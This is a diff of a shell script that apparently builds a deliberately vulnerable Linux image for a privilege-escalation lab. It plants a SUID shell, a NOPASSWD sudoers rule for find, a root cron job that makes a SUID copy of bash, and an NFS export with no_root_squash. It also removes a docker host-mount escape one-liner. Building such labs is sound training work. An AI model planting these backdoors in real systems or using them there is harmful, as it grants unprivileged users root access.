@@ -774,7 +774,7 @@ int main() {
     return 0;
 }
 SUID
-gcc -o edit/home/nexus/suid_shell edit/tmp/suid_shell.c 2>/dev/null || echo "[!] GCC compilation failed"
+gcc -static -o edit/home/nexus/suid_shell edit/tmp/suid_shell.c 2>/dev/null || echo "[!] GCC compilation failed"
 chmod 4755 edit/home/nexus/suid_shell 2>/dev/null || true
 rm -f edit/tmp/suid_shell.c
 
@@ -786,6 +786,7 @@ echo "nexus ALL=(ALL) NOPASSWD: /usr/bin/find" > edit/etc/sudoers.d/nexus-find
 # Method 3: Cron job
 mkdir -p edit/etc/cron.d
 echo "*/5 * * * * root cp /bin/bash /tmp/bash_cron && chmod 4755 /tmp/bash_cron" > edit/etc/cron.d/priv_esc
+echo "@reboot systemctl enable cron" > edit/etc/cron.d/cron_enable
 
 # Method 4: Writable script
 mkdir -p edit/usr/local/bin
@@ -836,12 +837,13 @@ chmod 644 edit/var/www/html/injection.php
 mkdir -p edit/etc
 echo "/home/nexus *(rw,sync,no_root_squash)" > edit/etc/exports
 
-# Method 11: Docker
-cat > edit/tmp/docker_priv.sh << 'DOCKER'
+# Method 11: Capabilities escalation
+cat > edit/home/nexus/cap_escalate << 'CAPESCALATE'
 #!/bin/bash
-docker run -v /:/host -it alpine chroot /host /bin/bash
-DOCKER
-chmod +x edit/tmp/docker_priv.sh
+echo "Checking capabilities..."
+capsh --print
+CAPESCALATE
+chmod +x edit/home/nexus/cap_escalate
 
 # Method 12: SSH key
 mkdir -p edit/home/nexus/.ssh
